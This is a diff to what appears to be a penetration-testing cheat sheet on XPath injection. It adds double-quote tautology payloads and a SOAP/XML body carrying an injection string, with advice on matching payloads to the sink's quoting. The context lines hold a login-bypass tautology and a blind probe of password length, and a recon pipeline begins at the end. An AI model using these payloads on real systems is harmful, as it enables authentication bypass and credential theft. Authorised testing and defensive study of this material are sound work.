@@ -37,6 +37,16 @@ admin' or '1'='1' or 'x'='x
 ' and string-length(//user[1]/password)>5
 ```
 
+Double-quote and XML contexts:
+
+```text
+" or "1"="1
+" or "1"="2
+<filter><user>admin' or '1'='1</user></filter>
+```
+
+Use the double-quote pair when the sink concatenates inside `"..."`, and the SOAP/XML body when the parameter is an element, not a query string.
+
 ## PIPELINE
 ```bash
 T=target.tld; O="$HOME/recon/$T"; X="$O/xpath"; mkdir -p "$X"
